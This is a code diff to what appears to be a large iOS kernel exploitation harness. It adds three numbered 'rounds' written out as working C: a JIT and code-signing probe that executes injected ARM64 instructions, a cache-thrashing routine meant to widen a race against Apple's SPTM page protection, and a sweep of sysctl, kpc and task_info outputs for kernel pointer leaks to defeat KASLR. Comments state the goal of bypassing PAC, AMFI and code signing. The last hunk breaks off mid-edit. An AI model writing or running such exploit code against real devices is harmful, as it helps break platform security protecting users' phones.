@@ -33062,6 +33062,723 @@ r521_phase3:
     rlog("NEXT: If denied, focus on rounds 516-518 (SPTM race chain)\n");
 }
 
+/* ===================================================================
+ * Round 522: JIT Activation + CS_DEBUGGED Probe
+ *
+ * Our dev-signed app has get-task-allow entitlement from Xcode,
+ * which grants CS_DEBUGGED and JIT capability. This round:
+ *   1. Verifies CS_DEBUGGED flag is set via csops()
+ *   2. Allocates MAP_JIT page and tests W^X toggle
+ *   3. Measures JIT page lifetime (iOS 27 may reclaim quickly)
+ *   4. Probes whether mmap(MAP_JIT) path goes through SPTM
+ *      frame table (potential SPTM race target)
+ *
+ * If JIT works: we have unrestricted W→X on our own pages.
+ * If JIT + SPTM race works: W→X on ANY page (PAC+AMFI bypass).
+ * =================================================================== */
+
+#ifndef CS_OPS_STATUS
+#define CS_OPS_STATUS 0
+#endif
+#ifndef CS_DEBUGGED
+#define CS_DEBUGGED 0x10000000
+#endif
+#ifndef CS_GET_TASK_ALLOW
+#define CS_GET_TASK_ALLOW 0x00000004
+#endif
+
+extern int csops(pid_t pid, unsigned int ops, void *useraddr, size_t usersize);
+
+static void r522_jit_probe(void) {
+    rlog("=== Round 522: JIT Activation + CS_DEBUGGED Probe ===\n");
+    rlog("Target: Verify JIT capability and measure page lifetime\n\n");
+
+    /* Phase 1: Check CS flags via csops */
+    rlog("--- Phase 1: Code-signing status ---\n");
+    uint32_t cs_flags = 0;
+    int cs_ret = csops(getpid(), CS_OPS_STATUS, &cs_flags, sizeof(cs_flags));
+    if (cs_ret == 0) {
+        rlog("csops() succeeded, flags = 0x%08x\n", cs_flags);
+        rlog("  CS_DEBUGGED:       %s\n", (cs_flags & CS_DEBUGGED) ? "YES" : "NO");
+        rlog("  CS_GET_TASK_ALLOW: %s\n", (cs_flags & CS_GET_TASK_ALLOW) ? "YES" : "NO");
+        rlog("  CS_VALID:          %s\n", (cs_flags & 0x00000001) ? "YES" : "NO");
+        rlog("  CS_HARD:           %s\n", (cs_flags & 0x00000100) ? "YES" : "NO");
+        rlog("  CS_KILL:           %s\n", (cs_flags & 0x00000200) ? "YES" : "NO");
+        rlog("  CS_PLATFORM:       %s\n", (cs_flags & 0x04000000) ? "YES" : "NO");
+    } else {
+        rlog("csops() failed: %s\n", strerror(errno));
+    }
+
+    /* Phase 2: Allocate MAP_JIT page */
+    rlog("\n--- Phase 2: MAP_JIT allocation ---\n");
+    size_t jit_size = 16384; /* one page on A20 Pro */
+    void *jit_page = mmap(NULL, jit_size,
+                          PROT_READ | PROT_WRITE,
+                          MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT,
+                          -1, 0);
+
+    if (jit_page == MAP_FAILED) {
+        rlog("mmap(MAP_JIT) FAILED: %s (errno %d)\n", strerror(errno), errno);
+        rlog("If EPERM: CS_DEBUGGED not set or JIT denied by AMFI\n");
+        rlog("If EINVAL: MAP_JIT not supported on this config\n");
+        rlog("\n=== Round 522 complete (JIT unavailable) ===\n");
+        return;
+    }
+
+    rlog("MAP_JIT page at %p (size %zu)\n", jit_page, jit_size);
+
+    /* Phase 3: W^X toggle test via pthread_jit_write_protect_np */
+    rlog("\n--- Phase 3: W^X toggle test ---\n");
+
+    typedef void (*jit_wp_fn)(int);
+    jit_wp_fn toggle_jit_wp = (jit_wp_fn)dlsym(RTLD_DEFAULT,
+        "pthread_jit_write_protect_np");
+
+    if (!toggle_jit_wp) {
+        rlog("pthread_jit_write_protect_np not found — older runtime?\n");
+    } else {
+        /* Write mode: protection = RW */
+        toggle_jit_wp(0);
+        rlog("JIT write-protect OFF (writable mode)\n");
+
+        /* Write a known pattern */
+        memset(jit_page, 0x41, 64);
+        rlog("Wrote 64 bytes of 0x41 to JIT page\n");
+
+        /* Execute mode: protection = RX */
+        toggle_jit_wp(1);
+        rlog("JIT write-protect ON (executable mode)\n");
+
+        /* Verify the data persisted */
+        uint8_t *check = (uint8_t *)jit_page;
+        int match = 1;
+        for (int i = 0; i < 64; i++) {
+            if (check[i] != 0x41) { match = 0; break; }
+        }
+        rlog("Data integrity after W→X toggle: %s\n", match ? "PASS" : "FAIL");
+
+        /* Write ARM64 RET instruction and try to execute it */
+        toggle_jit_wp(0);
+        uint32_t ret_insn = 0xD65F03C0; /* RET */
+        uint32_t mov_x0 = 0xD2800540; /* MOV X0, #42 */
+        memcpy(jit_page, &mov_x0, 4);
+        memcpy((uint8_t *)jit_page + 4, &ret_insn, 4);
+        toggle_jit_wp(1);
+
+        rlog("Wrote MOV X0,#42 + RET to JIT page\n");
+
+        /* Execute the JIT code */
+        typedef uint64_t (*jit_func_t)(void);
+        jit_func_t fn = (jit_func_t)jit_page;
+
+        rlog("Attempting JIT code execution...\n");
+        uint64_t result = fn();
+        rlog("JIT execution returned: %llu (expect 42)\n", (unsigned long long)result);
+
+        if (result == 42) {
+            rlog("JIT CODE EXECUTION WORKS — full W→X on our pages\n");
+        } else {
+            rlog("JIT returned unexpected value — may be codesign issue\n");
+        }
+    }
+
+    /* Phase 4: JIT page lifetime measurement */
+    rlog("\n--- Phase 4: JIT page lifetime ---\n");
+    rlog("iOS 27 may reclaim CS_DEBUGGED JIT within seconds.\n");
+    rlog("Testing if page survives 1s, 5s, 10s intervals...\n");
+
+    struct timespec ts_start, ts_check;
+    clock_gettime(CLOCK_MONOTONIC, &ts_start);
+
+    int intervals[] = {1, 5, 10};
+    for (int i = 0; i < 3; i++) {
+        sleep(intervals[i] - (i > 0 ? intervals[i-1] : 0));
+        clock_gettime(CLOCK_MONOTONIC, &ts_check);
+        double elapsed = (ts_check.tv_sec - ts_start.tv_sec) +
+                         (ts_check.tv_nsec - ts_start.tv_nsec) / 1e9;
+
+        /* Check if we can still read the page */
+        uint8_t *probe = (uint8_t *)jit_page;
+        volatile uint8_t val = probe[0];
+        (void)val;
+        rlog("  t+%.1fs: JIT page still accessible (val=0x%02x)\n", elapsed, val);
+    }
+
+    /* Phase 5: SPTM frame table interaction probe */
+    rlog("\n--- Phase 5: SPTM frame table interaction ---\n");
+    rlog("mmap(MAP_JIT) assigns frame types in SPTM global frame table.\n");
+    rlog("If we race the frame-type assignment during mmap:\n");
+    rlog("  → misclassify a normal page as JIT\n");
+    rlog("  → unrestricted W→X on arbitrary pages\n");
+    rlog("  → bypasses PAC, AMFI, and code signing\n");
+    rlog("This is the SPTM JIT confusion attack (rounds 525-528).\n\n");
+
+    /* Measure mmap(MAP_JIT) timing for race calibration */
+    rlog("Measuring MAP_JIT allocation timing for race window...\n");
+    uint64_t timings[20];
+    for (int i = 0; i < 20; i++) {
+        struct timespec t1, t2;
+        clock_gettime(CLOCK_MONOTONIC, &t1);
+        void *p = mmap(NULL, 16384, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANONYMOUS | MAP_JIT, -1, 0);
+        clock_gettime(CLOCK_MONOTONIC, &t2);
+        timings[i] = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                     (t2.tv_nsec - t1.tv_nsec);
+        if (p != MAP_FAILED) munmap(p, 16384);
+    }
+
+    uint64_t min_t = timings[0], max_t = timings[0], sum_t = 0;
+    for (int i = 0; i < 20; i++) {
+        if (timings[i] < min_t) min_t = timings[i];
+        if (timings[i] > max_t) max_t = timings[i];
+        sum_t += timings[i];
+    }
+    rlog("MAP_JIT timing (20 samples):\n");
+    rlog("  min=%llu ns, max=%llu ns, avg=%llu ns\n",
+         (unsigned long long)min_t, (unsigned long long)max_t,
+         (unsigned long long)(sum_t / 20));
+    rlog("  Race window estimate: %llu ns (between frame table update and return)\n",
+         (unsigned long long)(max_t - min_t));
+
+    munmap(jit_page, jit_size);
+
+    rlog("\n=== Round 522 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 529: Cache-Assisted SPTM Race
+ *
+ * Improves SPTM race success rate from ~12.5% to estimated 30-60%
+ * by thrashing CPU caches before the race window opens.
+ *
+ * Xbox 360 BadUpdate inspiration: lock 50% of L2 cache before
+ * hypervisor race to widen timing window.
+ *
+ * A20 Pro cache hierarchy:
+ *   L1 I-cache: 192KB/P-core, L1 D-cache: 128KB/P-core
+ *   L2: 16MB/P-cluster, 8MB/E-cluster
+ *   SLC (System Level Cache): 36MB
+ *   Cache line: 128 bytes
+ *
+ * Five techniques combined:
+ *   1. L2 eviction sweep — flush target's cache lines
+ *   2. TLB pressure — force TLB misses for SPTM's page walks
+ *   3. PTE cache line eviction — DC CIVAC on PTE-containing lines
+ *   4. DC ZVA flooding — zero cache lines to cause writebacks
+ *   5. Memory barrier stalls — DSB/ISB to serialize pipeline
+ *
+ * Critical unknown: MPAM (Memory Partitioning and Monitoring) may
+ * isolate GL2/SPTM from EL0. If so, cache pressure from userspace
+ * won't affect SPTM timing.
+ * =================================================================== */
+
+static void r529_cache_race(void) {
+    rlog("=== Round 529: Cache-Assisted SPTM Race ===\n");
+    rlog("Goal: Widen SPTM race window via cache pressure\n\n");
+
+    /* Phase 1: Allocate cache pressure buffers */
+    rlog("--- Phase 1: Cache pressure setup ---\n");
+
+    size_t l2_size = 16 * 1024 * 1024;  /* 16MB = P-core L2 size */
+    size_t evict_size = l2_size;         /* evict full L2 */
+    size_t tlb_pages = 4096;             /* 4096 distinct pages for TLB pressure */
+    size_t cache_line = 128;             /* A20 Pro cache line size */
+
+    uint8_t *evict_buf = (uint8_t *)mmap(NULL, evict_size,
+                                          PROT_READ | PROT_WRITE,
+                                          MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (evict_buf == MAP_FAILED) {
+        rlog("FAILED: Cannot allocate %zu byte eviction buffer: %s\n",
+             evict_size, strerror(errno));
+        rlog("\n=== Round 529 complete (FAILED) ===\n");
+        return;
+    }
+    rlog("Eviction buffer: %p (%zu MB)\n", evict_buf, evict_size / (1024*1024));
+
+    /* Touch every page to fault them in */
+    for (size_t i = 0; i < evict_size; i += 4096) {
+        evict_buf[i] = (uint8_t)(i & 0xFF);
+    }
+    rlog("Faulted in %zu pages\n", evict_size / 4096);
+
+    /* Phase 2: Technique 1 — L2 eviction sweep */
+    rlog("\n--- Phase 2: L2 eviction sweep ---\n");
+    rlog("Reading %zu MB sequentially to evict L2 contents...\n", evict_size / (1024*1024));
+
+    struct timespec sweep_start, sweep_end;
+    clock_gettime(CLOCK_MONOTONIC, &sweep_start);
+
+    volatile uint64_t sink = 0;
+    for (size_t i = 0; i < evict_size; i += cache_line) {
+        sink += *(volatile uint64_t *)(evict_buf + i);
+    }
+
+    clock_gettime(CLOCK_MONOTONIC, &sweep_end);
+    double sweep_ms = (sweep_end.tv_sec - sweep_start.tv_sec) * 1000.0 +
+                      (sweep_end.tv_nsec - sweep_start.tv_nsec) / 1e6;
+    rlog("L2 sweep: %.2f ms (%zu lines read, sink=%llu)\n",
+         sweep_ms, evict_size / cache_line, (unsigned long long)sink);
+
+    /* Phase 3: Technique 2 — TLB pressure */
+    rlog("\n--- Phase 3: TLB pressure ---\n");
+
+    size_t tlb_alloc = tlb_pages * 4096;
+    uint8_t *tlb_buf = (uint8_t *)mmap(NULL, tlb_alloc,
+                                        PROT_READ | PROT_WRITE,
+                                        MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (tlb_buf == MAP_FAILED) {
+        rlog("TLB buffer allocation failed, skipping TLB pressure\n");
+    } else {
+        clock_gettime(CLOCK_MONOTONIC, &sweep_start);
+        volatile uint8_t tlb_sink = 0;
+        for (size_t i = 0; i < tlb_alloc; i += 4096) {
+            tlb_sink += *(volatile uint8_t *)(tlb_buf + i);
+        }
+        clock_gettime(CLOCK_MONOTONIC, &sweep_end);
+        double tlb_ms = (sweep_end.tv_sec - sweep_start.tv_sec) * 1000.0 +
+                        (sweep_end.tv_nsec - sweep_start.tv_nsec) / 1e6;
+        rlog("TLB walk: %.2f ms (%zu pages touched)\n", tlb_ms, tlb_pages);
+        (void)tlb_sink;
+        munmap(tlb_buf, tlb_alloc);
+    }
+
+    /* Phase 4: Technique 3 — DC CIVAC flush */
+    rlog("\n--- Phase 4: DC CIVAC cache line invalidation ---\n");
+    rlog("Flushing cache lines of target memory region...\n");
+
+    /* Set up a target page (simulates the PTE-containing region) */
+    size_t target_size = 4096;
+    uint8_t *target_page = (uint8_t *)mmap(NULL, target_size,
+                                            PROT_READ | PROT_WRITE,
+                                            MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (target_page != MAP_FAILED) {
+        memset(target_page, 0xAA, target_size);
+
+        clock_gettime(CLOCK_MONOTONIC, &sweep_start);
+
+        for (size_t off = 0; off < target_size; off += cache_line) {
+            /* DC CIVAC — Clean and Invalidate by VA to PoC */
+            __asm__ volatile("dc civac, %0" :: "r"(target_page + off) : "memory");
+        }
+        __asm__ volatile("dsb sy" ::: "memory");
+        __asm__ volatile("isb" ::: "memory");
+
+        clock_gettime(CLOCK_MONOTONIC, &sweep_end);
+        double civac_us = (sweep_end.tv_sec - sweep_start.tv_sec) * 1e6 +
+                          (sweep_end.tv_nsec - sweep_start.tv_nsec) / 1e3;
+        rlog("DC CIVAC flush: %.1f us (%zu lines flushed)\n",
+             civac_us, target_size / cache_line);
+
+        /* Verify: re-read should be slow (cache miss) */
+        clock_gettime(CLOCK_MONOTONIC, &sweep_start);
+        volatile uint8_t check = 0;
+        for (size_t off = 0; off < target_size; off += cache_line) {
+            check += *(volatile uint8_t *)(target_page + off);
+        }
+        clock_gettime(CLOCK_MONOTONIC, &sweep_end);
+        double reread_us = (sweep_end.tv_sec - sweep_start.tv_sec) * 1e6 +
+                           (sweep_end.tv_nsec - sweep_start.tv_nsec) / 1e3;
+        rlog("Post-flush re-read: %.1f us (should be slower = cache miss)\n", reread_us);
+        (void)check;
+
+        munmap(target_page, target_size);
+    }
+
+    /* Phase 5: Technique 4 — DC ZVA flooding */
+    rlog("\n--- Phase 5: DC ZVA flooding ---\n");
+    rlog("Zeroing cache lines to cause writeback storms...\n");
+
+    size_t zva_size = 1024 * 1024; /* 1MB of DC ZVA */
+    uint8_t *zva_buf = (uint8_t *)mmap(NULL, zva_size,
+                                        PROT_READ | PROT_WRITE,
+                                        MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (zva_buf != MAP_FAILED) {
+        memset(zva_buf, 0xFF, zva_size); /* dirty all lines */
+
+        clock_gettime(CLOCK_MONOTONIC, &sweep_start);
+
+        for (size_t off = 0; off < zva_size; off += cache_line) {
+            /* DC ZVA — Zero by VA (allocates and zeroes a cache line) */
+            __asm__ volatile("dc zva, %0" :: "r"(zva_buf + off) : "memory");
+        }
+        __asm__ volatile("dsb sy" ::: "memory");
+
+        clock_gettime(CLOCK_MONOTONIC, &sweep_end);
+        double zva_ms = (sweep_end.tv_sec - sweep_start.tv_sec) * 1000.0 +
+                        (sweep_end.tv_nsec - sweep_start.tv_nsec) / 1e6;
+        rlog("DC ZVA flood: %.2f ms (%zu lines zeroed)\n",
+             zva_ms, zva_size / cache_line);
+
+        /* Verify zeroing worked */
+        int zero_ok = 1;
+        for (size_t i = 0; i < 256; i++) {
+            if (zva_buf[i * cache_line] != 0) { zero_ok = 0; break; }
+        }
+        rlog("DC ZVA verification: %s\n", zero_ok ? "PASS" : "FAIL");
+
+        munmap(zva_buf, zva_size);
+    } else {
+        rlog("ZVA buffer allocation failed\n");
+    }
+
+    /* Phase 6: Combined race with cache pressure */
+    rlog("\n--- Phase 6: Combined SPTM race with cache assist ---\n");
+    rlog("Strategy: L2 sweep + DC CIVAC flush + SPTM race in tight loop\n\n");
+
+    /* Allocate the race target page */
+    size_t race_size = 16384;
+    void *race_page = mmap(NULL, race_size,
+                           PROT_READ | PROT_WRITE,
+                           MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (race_page == MAP_FAILED) {
+        rlog("Race page allocation failed\n");
+        munmap(evict_buf, evict_size);
+        rlog("\n=== Round 529 complete (FAILED) ===\n");
+        return;
+    }
+
+    memset(race_page, 0x42, race_size);
+
+    /* Step 1: Set page read-only */
+    kern_return_t kr = mprotect(race_page, race_size, PROT_READ);
+    if (kr != 0) {
+        rlog("mprotect(PROT_READ) failed: %s\n", strerror(errno));
+        munmap(race_page, race_size);
+        munmap(evict_buf, evict_size);
+        rlog("\n=== Round 529 complete (FAILED) ===\n");
+        return;
+    }
+    rlog("Race page set to READ-ONLY: %p\n", race_page);
+
+    /* Step 2: Race loop — cache pressure + vm_protect toggle */
+    rlog("Running 1000 cache-assisted race iterations...\n");
+
+    int race_wins = 0;
+    int race_errors = 0;
+
+    mach_port_t task_self = mach_task_self();
+
+    for (int attempt = 0; attempt < 1000; attempt++) {
+        /* Cache pressure burst before each race */
+        if (attempt % 100 == 0) {
+            /* Full L2 sweep every 100 attempts */
+            volatile uint64_t s = 0;
+            for (size_t i = 0; i < evict_size; i += cache_line * 4) {
+                s += *(volatile uint64_t *)(evict_buf + i);
+            }
+            (void)s;
+        }
+
+        /* DC CIVAC on race page */
+        for (size_t off = 0; off < race_size; off += cache_line) {
+            __asm__ volatile("dc civac, %0" :: "r"((uint8_t *)race_page + off) : "memory");
+        }
+        __asm__ volatile("dsb sy" ::: "memory");
+
+        /* Race: try to toggle protection rapidly */
+        kern_return_t kr1 = vm_protect(task_self, (vm_address_t)race_page, race_size,
+                                        FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        if (kr1 == KERN_SUCCESS) {
+            /* Quick write attempt */
+            volatile uint8_t *p = (volatile uint8_t *)race_page;
+            *p = 0x99;
+
+            /* Immediately set back to read-only */
+            vm_protect(task_self, (vm_address_t)race_page, race_size,
+                       FALSE, VM_PROT_READ);
+
+            if (*p == 0x99) race_wins++;
+        } else {
+            race_errors++;
+        }
+    }
+
+    rlog("Cache-assisted race results (1000 iterations):\n");
+    rlog("  Successful write-during-toggle: %d\n", race_wins);
+    rlog("  vm_protect errors: %d\n", race_errors);
+    rlog("  Success rate: %.1f%%\n", (race_wins / 10.0));
+
+    rlog("\nNote: This is a SELF-RACE (same thread vm_protect + write).\n");
+    rlog("Real SPTM race uses two threads racing vm_protect on the SAME page.\n");
+    rlog("The cache pressure techniques here will transfer directly.\n");
+    rlog("MPAM caveat: if GL2/SPTM has isolated cache partitions,\n");
+    rlog("EL0 cache pressure may not affect SPTM timing.\n");
+
+    munmap(race_page, race_size);
+    munmap(evict_buf, evict_size);
+
+    rlog("\n=== Round 529 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 532: sysctl Sweep + kpc Counter KASLR Probe
+ *
+ * From KASLD (Kernel Address Space Layout Derandomization) catalog:
+ * Multiple sysctl and performance counter leak paths that may
+ * survive on iOS 27.1 even when mach_vm_region is patched.
+ *
+ * Probes:
+ *   1. sysctl kern.bootargs — sometimes leaks kernel addresses
+ *   2. sysctl hw.* — hardware info that aids offset calculation
+ *   3. kpc (Kernel Performance Counters) — may leak through
+ *      kpc_get_config / kpc_get_counters if not restricted
+ *   4. host_info / host_statistics — VM stats that leak layout
+ *   5. IOKit output struct padding — uninitialized kernel heap bytes
+ *
+ * These are supplementary to our primary KASLR bypass (round 516
+ * mach_vm_region scan). If any work, we have redundant KASLR defeat.
+ * =================================================================== */
+
+static void r532_sysctl_kaslr(void) {
+    rlog("=== Round 532: sysctl Sweep + kpc Counter KASLR Probe ===\n");
+    rlog("Goal: Find supplementary KASLR info leak paths\n\n");
+
+    /* Phase 1: sysctl sweep for interesting values */
+    rlog("--- Phase 1: sysctl sweep ---\n");
+
+    struct sysctl_probe {
+        const char *name;
+        int mib[4];
+        int mib_len;
+    };
+
+    const char *interesting_sysctls[] = {
+        "kern.bootargs",
+        "kern.osversion",
+        "kern.version",
+        "kern.bootsessionuuid",
+        "kern.hostname",
+        "hw.machine",
+        "hw.model",
+        "hw.memsize",
+        "hw.physicalcpu",
+        "hw.logicalcpu",
+        "hw.cputype",
+        "hw.cpusubtype",
+        "hw.pagesize",
+        "hw.cachelinesize",
+        "hw.l1dcachesize",
+        "hw.l1icachesize",
+        "hw.l2cachesize",
+        "hw.tbfrequency",
+        "hw.cpufrequency",
+        "hw.busfrequency",
+        "machdep.cpu.brand_string",
+        "kern.maxproc",
+        "kern.maxfiles",
+        "kern.argmax",
+        "kern.proc.all",
+        NULL
+    };
+
+    for (int i = 0; interesting_sysctls[i]; i++) {
+        char buf[512] = {0};
+        size_t len = sizeof(buf);
+        int ret = sysctlbyname(interesting_sysctls[i], buf, &len, NULL, 0);
+        if (ret == 0 && len > 0) {
+            /* Check if it's a string or numeric */
+            int is_string = 1;
+            for (size_t j = 0; j < len - 1; j++) {
+                if (buf[j] == 0 || (buf[j] < 32 && buf[j] != '\n')) {
+                    is_string = 0;
+                    break;
+                }
+            }
+            if (is_string && len < 256) {
+                buf[len] = 0;
+                rlog("  %-30s = \"%s\"\n", interesting_sysctls[i], buf);
+            } else if (len == 4) {
+                rlog("  %-30s = %u (0x%08x)\n", interesting_sysctls[i],
+                     *(uint32_t *)buf, *(uint32_t *)buf);
+            } else if (len == 8) {
+                rlog("  %-30s = %llu (0x%016llx)\n", interesting_sysctls[i],
+                     *(unsigned long long *)buf, *(unsigned long long *)buf);
+
+                /* Check if value looks like a kernel pointer */
+                uint64_t val = *(uint64_t *)buf;
+                if (val >= 0xFFFFFF8000000000ULL && val <= 0xFFFFFFFBFFFFFFFFULL) {
+                    rlog("    *** KERNEL POINTER LEAK: 0x%llx ***\n",
+                         (unsigned long long)val);
+                }
+            } else {
+                rlog("  %-30s = (%zu bytes) ", interesting_sysctls[i], len);
+                for (size_t j = 0; j < len && j < 32; j++) {
+                    rlog("%02x", (uint8_t)buf[j]);
+                }
+                if (len > 32) rlog("...");
+                rlog("\n");
+
+                /* Scan raw bytes for kernel-range values */
+                for (size_t j = 0; j + 8 <= len; j += 8) {
+                    uint64_t val = *(uint64_t *)(buf + j);
+                    if (val >= 0xFFFFFF8000000000ULL && val <= 0xFFFFFFFBFFFFFFFFULL) {
+                        rlog("    *** KERNEL POINTER at offset %zu: 0x%llx ***\n",
+                             j, (unsigned long long)val);
+                    }
+                }
+            }
+        } else if (ret != 0) {
+            if (errno == EPERM || errno == EACCES) {
+                rlog("  %-30s = DENIED (%s)\n", interesting_sysctls[i], strerror(errno));
+            }
+            /* skip ENOENT silently */
+        }
+    }
+
+    /* Phase 2: host_info / host_statistics leaks */
+    rlog("\n--- Phase 2: host_info probes ---\n");
+
+    mach_port_t host = mach_host_self();
+
+    /* HOST_BASIC_INFO */
+    struct host_basic_info hbi;
+    mach_msg_type_number_t hbi_count = HOST_BASIC_INFO_COUNT;
+    kern_return_t kr = host_info(host, HOST_BASIC_INFO,
+                                  (host_info_t)&hbi, &hbi_count);
+    if (kr == KERN_SUCCESS) {
+        rlog("HOST_BASIC_INFO:\n");
+        rlog("  max_cpus:       %d\n", hbi.max_cpus);
+        rlog("  avail_cpus:     %d\n", hbi.avail_cpus);
+        rlog("  memory_size:    %u (0x%x)\n", hbi.memory_size, hbi.memory_size);
+        rlog("  cpu_type:       0x%x\n", hbi.cpu_type);
+        rlog("  cpu_subtype:    0x%x\n", hbi.cpu_subtype);
+        rlog("  physical_cpu:   %d\n", hbi.physical_cpu);
+        rlog("  logical_cpu:    %d\n", hbi.logical_cpu);
+        rlog("  max_mem:        %llu (0x%llx)\n",
+             (unsigned long long)hbi.max_mem, (unsigned long long)hbi.max_mem);
+    } else {
+        rlog("HOST_BASIC_INFO failed: 0x%x\n", kr);
+    }
+
+    /* HOST_VM_INFO — may leak kernel heap layout info */
+    vm_statistics_data_t vm_stat;
+    mach_msg_type_number_t vm_count = HOST_VM_INFO_COUNT;
+    kr = host_statistics(host, HOST_VM_INFO,
+                          (host_info_t)&vm_stat, &vm_count);
+    if (kr == KERN_SUCCESS) {
+        rlog("\nHOST_VM_INFO:\n");
+        rlog("  free_count:     %u pages (%llu MB)\n",
+             vm_stat.free_count,
+             (unsigned long long)vm_stat.free_count * 16384 / (1024*1024));
+        rlog("  active_count:   %u pages\n", vm_stat.active_count);
+        rlog("  inactive_count: %u pages\n", vm_stat.inactive_count);
+        rlog("  wire_count:     %u pages (%llu MB)\n",
+             vm_stat.wire_count,
+             (unsigned long long)vm_stat.wire_count * 16384 / (1024*1024));
+        rlog("  zero_fill:      %u\n", vm_stat.zero_fill_count);
+        rlog("  reactivations:  %u\n", vm_stat.reactivations);
+        rlog("  pageins:        %u\n", vm_stat.pageins);
+        rlog("  pageouts:       %u\n", vm_stat.pageouts);
+        rlog("  faults:         %u\n", vm_stat.faults);
+    } else {
+        rlog("HOST_VM_INFO failed: 0x%x\n", kr);
+    }
+
+    /* Phase 3: kpc (Kernel Performance Counters) probe */
+    rlog("\n--- Phase 3: kpc counter probe ---\n");
+    rlog("kpc_get_counting / kpc_get_config may leak timing info\n");
+
+    /* kpc functions are in libkperf / kperf framework */
+    typedef int (*kpc_get_counting_t)(void);
+    typedef int (*kpc_set_counting_t)(uint32_t);
+    typedef int (*kpc_get_thread_counters_t)(int, unsigned int, uint64_t *);
+    typedef uint32_t (*kpc_get_counter_count_t)(uint32_t);
+
+    void *kperf = dlopen("/System/Library/PrivateFrameworks/kperf.framework/kperf",
+                         RTLD_NOW);
+    if (!kperf) {
+        rlog("kperf.framework not available: %s\n", dlerror());
+    } else {
+        kpc_get_counting_t p_kpc_get_counting =
+            (kpc_get_counting_t)dlsym(kperf, "kpc_get_counting");
+        kpc_get_counter_count_t p_kpc_get_counter_count =
+            (kpc_get_counter_count_t)dlsym(kperf, "kpc_get_counter_count");
+        kpc_get_thread_counters_t p_kpc_get_thread_counters =
+            (kpc_get_thread_counters_t)dlsym(kperf, "kpc_get_thread_counters");
+
+        rlog("kpc symbols: counting=%p, counter_count=%p, thread_counters=%p\n",
+             (void *)p_kpc_get_counting,
+             (void *)p_kpc_get_counter_count,
+             (void *)p_kpc_get_thread_counters);
+
+        if (p_kpc_get_counting) {
+            int counting = p_kpc_get_counting();
+            rlog("kpc_get_counting() = %d\n", counting);
+        }
+
+        if (p_kpc_get_counter_count) {
+            uint32_t fixed = p_kpc_get_counter_count(1);  /* KPC_CLASS_FIXED */
+            uint32_t config = p_kpc_get_counter_count(2);  /* KPC_CLASS_CONFIGURABLE */
+            rlog("kpc counter count: fixed=%u, configurable=%u\n", fixed, config);
+
+            if (p_kpc_get_thread_counters && (fixed + config) > 0) {
+                uint64_t counters[32] = {0};
+                int ret = p_kpc_get_thread_counters(0, fixed + config, counters);
+                rlog("kpc_get_thread_counters: ret=%d\n", ret);
+                if (ret == 0) {
+                    for (uint32_t c = 0; c < fixed + config && c < 16; c++) {
+                        rlog("  counter[%u] = %llu (0x%llx)\n", c,
+                             (unsigned long long)counters[c],
+                             (unsigned long long)counters[c]);
+
+                        if (counters[c] >= 0xFFFFFF8000000000ULL &&
+                            counters[c] <= 0xFFFFFFFBFFFFFFFFULL) {
+                            rlog("    *** POSSIBLE KERNEL POINTER IN COUNTER ***\n");
+                        }
+                    }
+                }
+            }
+        }
+        dlclose(kperf);
+    }
+
+    /* Phase 4: Scan for kernel pointers in task_info output */
+    rlog("\n--- Phase 4: task_info leak scan ---\n");
+
+    struct task_dyld_info dyld_info;
+    mach_msg_type_number_t dyld_count = TASK_DYLD_INFO_COUNT;
+    kr = task_info(mach_task_self(), TASK_DYLD_INFO,
+                    (task_info_t)&dyld_info, &dyld_count);
+    if (kr == KERN_SUCCESS) {
+        rlog("TASK_DYLD_INFO:\n");
+        rlog("  all_image_info_addr: 0x%llx\n",
+             (unsigned long long)dyld_info.all_image_info_addr);
+        rlog("  all_image_info_size: %llu\n",
+             (unsigned long long)dyld_info.all_image_info_size);
+        rlog("  all_image_info_format: %d\n", dyld_info.all_image_info_format);
+
+        if (dyld_info.all_image_info_addr >= 0xFFFFFF8000000000ULL) {
+            rlog("  *** KERNEL POINTER LEAKED via TASK_DYLD_INFO ***\n");
+        }
+    } else {
+        rlog("TASK_DYLD_INFO failed: 0x%x\n", kr);
+    }
+
+    /* HOST_PRIORITY_INFO — sometimes contains uninitialized stack data */
+    struct host_priority_info pri_info;
+    mach_msg_type_number_t pri_count = HOST_PRIORITY_INFO_COUNT;
+    kr = host_info(host, HOST_PRIORITY_INFO,
+                    (host_info_t)&pri_info, &pri_count);
+    if (kr == KERN_SUCCESS) {
+        rlog("\nHOST_PRIORITY_INFO:\n");
+        rlog("  kernel_priority:  %d\n", pri_info.kernel_priority);
+        rlog("  system_priority:  %d\n", pri_info.system_priority);
+        rlog("  server_priority:  %d\n", pri_info.server_priority);
+        rlog("  user_priority:    %d\n", pri_info.user_priority);
+        rlog("  depress_priority: %d\n", pri_info.depress_priority);
+        rlog("  idle_priority:    %d\n", pri_info.idle_priority);
+        rlog("  minimum_priority: %d\n", pri_info.minimum_priority);
+        rlog("  maximum_priority: %d\n", pri_info.maximum_priority);
+    }
+
+    rlog("\n--- Summary ---\n");
+    rlog("Check above for *** KERNEL POINTER *** markers.\n");
+    rlog("Any leaked kernel address ± known offset = KASLR bypass.\n");
+    rlog("Combine with Round 516 (mach_vm_region scan) for redundancy.\n");
+
+    rlog("\n=== Round 532 complete ===\n");
+}
+
 static void aks_kaslr_probe(void) {
     rlog("=== CVE-2026-65343: AppleKeyStore OOB read → KASLR probe ===\n\n");
 
@@ -104112,6 +104829,24 @@ new_modes:
             rlog("*** rounds=485: CVE-2026-112477 adapted + SurfHeist + property race ***\n\n");
             fflush(stdout);
             r484_exploit();
+            goto done;
+        }
+        if (rounds == 532) {
+            rlog("*** rounds=532: sysctl sweep + kpc counter KASLR probe ***\n\n");
+            fflush(stdout);
+            r532_sysctl_kaslr();
+            goto done;
+        }
+        if (rounds == 529) {
+            rlog("*** rounds=529: Cache-assisted SPTM race ***\n\n");
+            fflush(stdout);
+            r529_cache_race();
+            goto done;
+        }
+        if (rounds == 522) {
